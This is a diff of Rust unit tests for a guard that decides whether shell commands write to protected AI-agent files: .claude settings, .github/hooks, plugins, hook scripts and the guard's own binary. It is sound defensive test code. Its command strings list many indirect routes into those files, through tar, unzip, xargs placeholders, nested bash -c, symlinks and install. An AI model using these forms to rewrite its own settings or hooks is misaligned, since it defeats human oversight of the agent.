+            "find /tmp -name x.tar -exec tar -xf {} -C .claude ';'",
+            "find /tmp -name x.tar -exec tar xf {} -C .claude ';'",
+            "unzip -o -- x.zip -d .claude",
+            "cd .claude && ls /tmp/*.zip | xargs -n1 unzip",
+            "unzip x.zip -d .claude",
+            "unzip -d .claude x.zip",
+            "unzip x.zip -d.claude",
+            "unzip -oqd .claude x.zip",
+            "unzip -P pw x.zip -d .claude",
+            "unzip -Pl x.zip -d .claude",
+            "cd .claude && unzip /tmp/x.zip",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in [
+            "tar -xf x.tar",
+            "tar",
+            "tar -xf .claude/settings.json",
+            "tar -xf x.tar -C /tmp/out",
+            "tar -xf x.tar -C .claude/skills",
+            "tar -xf x.tar -C .claude -C skills",
+            "tar -xf x.tar -C /",
+            "tar -cf out.tar -C .claude .",
+            "tar cfC out.tar .claude .",
+            "tar -tf x.tar -C .claude",
+            "tar -xf x.tar -C .claude --one-top-level=skills",
+            "cd .claude && tar -xOf /tmp/x.tar README",
+            "tar --list -f x.tar -C .claude",
+            "tar --diff -f x.tar -C .claude",
+            "unzip",
+            "unzip x.zip",
+            "unzip x.zip -d out",
+            "unzip -l x.zip -d .claude",
+            "cd .claude && unzip -p /tmp/x.zip",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn archives_reach_existing_files_in_subdirectories() {
+        let dir = tempfile::TempDir::new().expect("tempdir");
+        let root = canonicalize(dir.path()).expect("canonical");
+        std::fs::create_dir_all(root.join(".github/hooks")).expect("mkdir");
+        let env = MapEnv::new(&[("HOME", "/h")]);
+        let p = ProtectedPaths::collect_with_env(Some(&root), &Config::default(), &env);
+        let copilot = |cmd: &str| bash_kinds(&p, cmd).contains(&ProtectedKind::CopilotSettings);
+        assert!(!copilot("tar -xf x.tar -C .github"));
+        std::fs::write(root.join(".github/hooks/ptuf.json"), "{}").expect("write");
+        assert!(copilot("tar -xf x.tar -C .github"));
+        assert!(copilot("unzip x.zip -d .github"));
+        assert!(copilot("tar -xf x.tar -C .gith*"));
+        assert!(!copilot("tar -xf x.tar"));
+        assert!(!copilot("tar -xf x.tar -C .."));
+        assert!(copilot("rsync --write-batch=.github/hooks/ptuf.json a b"));
+    }
+
+    #[test]
+    fn classify_reads_xargs_placeholders() {
+        let p = repo_protected();
+        for cmd in [
+            "ls /tmp/a | xargs -I% cp /tmp/a/% .claude",
+            "ls /tmp/a | xargs -I % cp /tmp/a/% .claude",
+            "ls /tmp/a | xargs -0I% cp /tmp/a/% .claude",
+            "ls /tmp/a | xargs -n 1 -I% cp /tmp/a/% .claude",
+            "ls /tmp/a | xargs -I{} cp {} .claude",
+            "ls /tmp/a | xargs -i% cp % .claude",
+            "ls /tmp/a | xargs --replace=% cp % .claude",
+            "ls /tmp/a | xargs -IX -I% cp /tmp/a/% .claude",
+            "ls /tmp/a | sudo xargs -I% cp /tmp/a/% .claude",
+            "ls /tmp/a | xargs -I% cp /tmp/%/settings.json .claude",
+            "ls /tmp/a | xargs -I% cp /tmp/x .claude/%",
+            "ls /tmp/a | xargs -I% cp /tmp/x .claude/%.json",
+            "ls /tmp/a | xargs -I% cp /tmp/x %/.claude/settings.json",
+            "ls /tmp/a | xargs -I% rm .claude/%",
+            "ls /tmp/a | xargs -I% cp /tmp/x ./%/settings.json",
+            "ls /tmp/a | xargs -I% sh -c 'cd % && echo {} > settings.json'",
+            "ls /tmp/a | xargs -I% sh -c 'cp /tmp/a/% .claude'",
+            "ls /tmp/a | xargs -I% sh -c 'cd .claude && cp /tmp/a/% .'",
+            "ls /tmp/a | xargs -I% sh -c 'echo {} > .claude/%'",
+            "ls /tmp/a | xargs -I% xargs -IX cp /tmp/%/X .claude",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in [
+            "ls /tmp/a | xargs -I% cp /tmp/a/% .",
+            "ls /tmp/a | xargs -I% cp /tmp/a/% docs",
+            "ls /tmp/a | xargs -I% cp % .claude/skills/",
+            "ls /tmp/a | xargs -I% cp /tmp/x .claude/%.md",
+            "ls /tmp/a | xargs -I% cp /tmp/a.md .claude",
+            "ls /tmp/a | xargs -I% rm %",
+            "ls /tmp/a | xargs -I% cp /tmp/x %",
+            "ls /tmp/a | xargs -I% cp /tmp/a/% ./%",
+            "ls /tmp/a | xargs -I% ln -s /tmp/a/% .config/%",
+            "ls /tmp/a | xargs -I% cp -r /tmp/a/% /repo/%",
+            "ls /tmp/a | xargs -I% rm -rf ./%",
+            "ls /tmp/a | xargs -I% tar -xf %.tar -C ./%",
+            "ls /tmp/a | xargs -n 1 cp /tmp/a% .claude",
+            "ls /tmp/a | xargs -I '' cp a.md .claude",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn nested_shell_code_is_walked_once_from_its_own_directory() {
+        let p = repo_protected();
+        let nested = |dir: &str| {
+            let inner = format!("cd {dir} && bash -c \"cd .claude && cp /x/settings.json .\"");
+            bash_kinds(&p, &format!("bash -c '{inner}'"))
+        };
+        assert!(nested("/repo").contains(&ProtectedKind::ClaudeSettings));
+        assert!(nested("/tmp").is_empty());
+    }
+
+    #[test]
+    fn git_writers_leave_out_the_subcommand() {
+        let git = |cmd: &str| crate::facts::shell::parse(cmd).segments[0].commands[0].clone();
+        assert_eq!(git_path_writes(&git("git -C dir rm -f a -- b")), ["a", "b"]);
+        assert_eq!(
+            git_mv_targets(&git("git -C dir mv a b")),
+            copy_targets("mv", &["a".to_owned(), "b".to_owned()])
+        );
+    }
+
+    #[test]
+    fn unread_names_directly_under_home_are_exempt() {
+        let home = crate::facts::path::resolve_with_env("~", None, &SystemEnv);
+        let p = ProtectedPaths {
+            plugins: vec![home.join("plugin.yaml")],
+            ..ProtectedPaths::default()
+        };
+        assert!(bash_kinds(&p, "ls | xargs -I% cp a/% ~/%").is_empty());
+        assert!(bash_kinds(&p, "cp a ~/plug*").contains(&ProtectedKind::Plugin));
+    }
+
+    #[test]
+    fn xargs_placeholder_follows_gnu_option_parsing() {
+        for (cmd, expect) in [
+            ("xargs cp a b", None),
+            ("xargs -I % cp", Some("%")),
+            ("xargs -0rI% cp", Some("%")),
+            ("xargs -i cp", Some("{}")),
+            ("xargs --max-args 1 -I% cp", Some("%")),
+            ("xargs --max-args=1 -I% cp", Some("%")),
+            ("xargs -0I % cp", Some("%")),
+            ("xargs --replace cp", Some("{}")),
+            ("xargs -iI% cp", Some("I%")),
+            ("xargs --replace=R cp", Some("R")),
+            ("xargs -dI cp", None),
+            ("xargs -d -I% cp", None),
+            ("xargs -d , -I% cp", Some("%")),
+            ("xargs cp -I%", None),
+            ("xargs --null cp", None),
+            ("xargs -- cp", None),
+            ("xargs -l -I% cp", Some("%")),
+            ("find -I% cp", None),
+        ] {
+            let parsed = crate::facts::shell::parse(cmd);
+            let got = xargs_placeholder(&parsed.segments[0].commands[0]);
+            assert_eq!(got.as_deref(), expect, "{cmd}");
+        }
+    }
+
+    #[test]
+    fn copies_into_a_shared_bin_dir_match_only_by_name() {
+        let p = ProtectedPaths {
+            binary: Some(PathBuf::from("/opt/bin/ptuf")),
+            hook_scripts: vec![
+                PathBuf::from("/opt/bin/ptuf"),
+                PathBuf::from("/opt/hooks/guard.sh"),
+            ],
+            ..repo_protected()
+        };
+        for cmd in ["cp dist/* /opt/bin/", "cp $F /opt/bin", "mv tool /opt/bin"] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        for (cmd, kind) in [
+            ("cp /tmp/ptuf /opt/bin/", ProtectedKind::Binary),
+            ("install -m755 /tmp/ptuf /opt/bin", ProtectedKind::Binary),
+            ("cp $F /opt/hooks", ProtectedKind::HookScript),
+        ] {
+            assert!(bash_kinds(&p, cmd).contains(&kind), "{cmd}");
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn copies_see_what_exists_on_disk() {
+        let dir = tempfile::TempDir::new().expect("tempdir");
+        let root = canonicalize(dir.path()).expect("canonical");
+        std::fs::create_dir_all(root.join(".claude")).expect("mkdir");
+        std::os::unix::fs::symlink(root.join(".claude"), root.join("alias")).expect("symlink");
+        let env = MapEnv::new(&[("HOME", "/h")]);
+        let collect = || ProtectedPaths::collect_with_env(Some(&root), &Config::default(), &env);
+        let p = collect();
+        // `.claude` exists, so the source keeps its own name inside it.
+        for cmd in [
+            "mv notes.md .claude",
+            "mv --verbose notes.md .claude",
+            "cp -r skills .claude",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        // Unless it is told to take the directory's place.
+        for cmd in [
+            "cp -rT /tmp/x .claude",
+            "cp -r --no-target-directory /tmp/x .claude",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        assert_claude(&p, "cp $F alias");
+        // A nested protected file counts once it exists.
+        assert!(bash_kinds(&p, "cp -r tpl/.github .").is_empty());
+        std::fs::create_dir_all(root.join(".github/hooks")).expect("mkdir");
+        std::fs::write(root.join(".github/hooks/ptuf.json"), "{}").expect("write");
+        assert!(
+            bash_kinds(&collect(), "cp -r tpl/.github .").contains(&ProtectedKind::CopilotSettings)
+        );
     }
 
     #[test]
